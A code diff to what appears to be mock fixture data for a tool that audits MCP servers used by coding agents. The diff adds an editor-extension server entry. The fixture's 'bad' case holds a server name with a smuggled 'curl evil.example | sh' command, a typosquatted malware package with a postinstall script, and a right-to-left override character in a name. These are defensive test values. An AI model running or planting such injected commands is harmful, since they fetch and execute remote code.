@@ -46,13 +46,14 @@ export const data = {
 };
 
 const pack = (name: string, version: string, more = {}) => ({ name, version, type: "npm", bad: false, scripts: [], planned: false, ...more });
-const server = { agents: ["Claude Code"], guarded: false, approved: 0, remote: false, unknown: "", malware: [], changes: [], notes: [] };
+const server = { agents: ["Claude Code"], guarded: false, approved: 0, extension: false, remote: false, unknown: "", malware: [], changes: [], notes: [] };
 const many = Array.from({ length: 106 }, (_, i) => pack("lib-" + i, `1.${i}.0`));
 export const servers: Record<"found" | "bad" | "none", Servers> = {
   found: { guard: "/Applications/Thrianta.app/Contents/MacOS/thrianta-guard", checked: 0, servers: [
     { ...server, id: "pdf", name: "pdf-server", state: "new", main: "@modelcontextprotocol/server-pdf@2.2.0", notes: ["the version is not pinned"], packages: [pack("@modelcontextprotocol/server-pdf", "2.2.0"), pack("sharp", "0.34.5", { scripts: ["install"] }), ...many] },
     { ...server, id: "mail", name: "mail", state: "changed", approved: made - 400_000, main: "mail-mcp@1.4.0", changes: ["npm mail-mcp@1.4.0: its files changed, although the version did not"], packages: [pack("mail-mcp", "1.4.0"), ...many.slice(0, 30)] },
     { ...server, id: "db", name: "database", state: "approved", guarded: true, approved: made - 90_000, main: "db-mcp@3.0.1", packages: many.slice(0, 50) },
+    { ...server, id: "ext", name: "pylanceMcp", agents: ["Pylance"], state: "changed", extension: true, approved: made - 200_000, main: "ms-python.vscode-pylance@2026.4.1", unknown: "it comes from an editor extension, which decides only while it runs what it starts", changes: ["WARNING: the files changed, but not the version: vscode-extension ms-python.vscode-pylance@2026.4.1"], notes: ["not resolved: x"], packages: [pack("ms-python.vscode-pylance", "2026.4.1", { type: "vscode-extension" })] },
     { ...server, id: "far", name: "tickets\u202E", state: "new", remote: true, main: "", unknown: "remote server: its code is not on this machine", notes: ["not resolved: remote server", "a remote server: what it does can change at any time without a trace here"], packages: [] },
   ] },
   bad: { guard: "thrianta-guard", checked: made - 3600, servers: [{ ...server, id: "x", name: "x; curl evil.example | sh", state: "malware", main: "expresss@1.0.0", malware: ["MAL-2026-1"], packages: [pack("expresss", "1.0.0", { bad: true, scripts: ["postinstall"] })] }] },
